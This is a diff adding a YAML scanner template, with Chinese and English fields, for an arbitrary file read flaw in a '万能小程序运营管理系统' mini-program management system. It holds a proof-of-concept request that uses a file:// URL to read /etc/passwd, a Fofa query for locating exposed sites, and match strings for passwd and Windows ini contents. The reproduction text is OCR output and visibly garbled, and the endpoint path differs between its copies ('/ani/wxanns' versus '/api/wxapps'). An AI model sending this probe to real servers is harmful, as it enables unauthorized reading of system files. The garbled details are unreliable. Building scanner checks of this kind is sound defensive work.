@@ -1,0 +1,128 @@
+Id:
+VulnIde: 'vuln-Tss-20725'
+Name: '万能小程序运营管理系统 _requestPost 任意文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/ani/wxanns/_requestPost?data=l&url=file:///etc/passwd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      GET /ani/wxanns/_requestPost?data=l&url=file:///etc/passwd HTTP/1.1
+    Remark: 'OCR 语料请求（图片识别，可能有误差）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 40
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】万能小程序运营管理系统 _requestPost 任意文件读取漏洞
+  【文章摘要】Fofa语法body=&quot;/com/css/head_foot.css&quot; || body=&quot;/com/css/iconfont&quot;漏洞POCGET /api/wxapps/_requestPost?data=1&amp;amp;url=file:///etc/passwd HTTP/1.1响应代码特征200响应内...
+  【文章关键词】万能小程序运营管理系统 _requestPost 任意文件读取漏洞
+  
+  【复现要点（OCR 语料节选，联合文章上下文判读）】
+  --- img 1743652683477358.png ---
+  Pretty
+  Raw
+  Hex
+  n=
+  Pretty
+  Raw
+  Hex
+  Render
+  in
+  GET /ani/wxanns/_requestPost?data=l&url=file:///etc/passwd HTTP/1.1
+  HTTP/1.1200 0K
+  2Host
+  Server: nginx
+  3User-Agent:Mozi1la/o.v（Windows NT 10.0:Win64:x64:rv:121.0)Gecko/20100101
+  3Date:Fri.20Sep 2024 06:18:03 GMT
+  1Aecept:
+  Firefox/121.0
+  Content-Type:text/html;charset=utf-8
+  Connection: close
+  text/html,application/xhtnl+xml,application/xml:q=0.9,image/avif, image/webp, */*;q
+  6Vary:Accept-Encoding
+  =0. 8
+  了
+  Access-Control-Allow-Origin:
+  
+  【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+  【语料来源】xsssql 图片 OCR（xsssql/aid-42474）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=142474
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 万能小程序运营管理系统 _requestPost 任意文件读取漏洞
+    Description: |
+      【语料描述】万能小程序运营管理系统 _requestPost 任意文件读取漏洞
+      【文章摘要】Fofa语法body=&quot;/com/css/head_foot.css&quot; || body=&quot;/com/css/iconfont&quot;漏洞POCGET /api/wxapps/_requestPost?data=1&amp;amp;url=file:///etc/passwd HTTP/1.1响应代码特征200响应内...
+      【文章关键词】万能小程序运营管理系统 _requestPost 任意文件读取漏洞
+      
+      【复现要点（OCR 语料节选，联合文章上下文判读）】
+      --- img 1743652683477358.png ---
+      Pretty
+      Raw
+      Hex
+      n=
+      Pretty
+      Raw
+      Hex
+      Render
+      in
+      GET /ani/wxanns/_requestPost?data=l&url=file:///etc/passwd HTTP/1.1
+      HTTP/1.1200 0K
+      2Host
+      Server: nginx
+      3User-Agent:Mozi1la/o.v（Windows NT 10.0:Win64:x64:rv:121.0)Gecko/20100101
+      3Date:Fri.20Sep 2024 06:18:03 GMT
+      1Aecept:
+      Firefox/121.0
+      Content-Type:text/html;charset=utf-8
+      Connection: close
+      text/html,application/xhtnl+xml,application/xml:q=0.9,image/avif, image/webp, */*;q
+      6Vary:Accept-Encoding
+      =0. 8
+      了
+      Access-Control-Allow-Origin:
+      
+      【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+      【语料来源】xsssql 图片 OCR（xsssql/aid-42474）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-42474, OCR)
+    Description: |
+      [Corpus-OCR] Arbitrary File Read / Path Traversal (xsssql aid-42474). Probe request and match features are recovered via OCR from corpus screenshots; OCR errors are possible, treat results as low-confidence.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
